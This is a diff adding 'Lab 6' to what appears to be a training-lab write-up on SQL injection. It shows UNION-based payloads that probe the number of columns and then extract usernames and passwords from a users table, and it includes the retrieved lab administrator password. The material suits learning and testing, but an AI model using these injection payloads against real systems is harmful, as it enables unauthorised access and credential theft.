@@ -84,3 +84,19 @@ This gives us `200 OK`, meaning we are working with two columns that accept text
 
 This results in `8.0.42-0ubuntu0.20.04.1`.
 
+## Lab 6: SQL injection UNION attack, retrieving data from other tables
+
+Once again utilizing UNION, we can actually treat the columns as a legitimate query. After SELECT, we can choose a table. The first step of the process is seeing how many columns we even have, and if they show text:
+
+```text
+'+UNION+SELECT+NULL,NULL--        --> 200 OK (2 columns)
+'+UNION+SELECT+'abc','def'--      --> 200 OK (Both columns are text)
+```
+
+Now with UNION SELECT, we can append table query results to the main query:
+
+```text
+'+UNION+SELECT+username,+password+FROM+users--
+```
+
+Scrolling down in the results show various usernames throughout the document including the password for `administrator`, which is `81vlplb22fio1f5o2b75`.
